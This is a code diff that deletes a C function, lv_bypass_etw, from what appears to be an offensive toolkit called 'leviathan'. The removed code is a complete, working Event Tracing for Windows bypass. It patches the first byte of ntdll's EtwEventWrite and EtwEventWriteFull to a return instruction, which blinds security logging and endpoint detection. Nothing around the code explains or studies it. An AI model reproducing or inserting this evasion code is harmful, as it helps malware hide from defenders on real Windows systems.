@@ -1,2 +1,0 @@
-#include "../include/leviathan.h"
-void lv_bypass_etw(void){HMODULE n=GetModuleHandleA("ntdll.dll");if(!n)n=LoadLibraryA("ntdll.dll");if(!n)return;u8*e=(u8*)GetProcAddress(n,"EtwEventWrite");if(e){DWORD o;VirtualProtect(e,4,0x40,&o);e[0]=0xC3;VirtualProtect(e,4,o,&o);}u8*ef=(u8*)GetProcAddress(n,"EtwEventWriteFull");if(ef){DWORD o;VirtualProtect(ef,4,0x40,&o);ef[0]=0xC3;VirtualProtect(ef,4,o,&o);}}
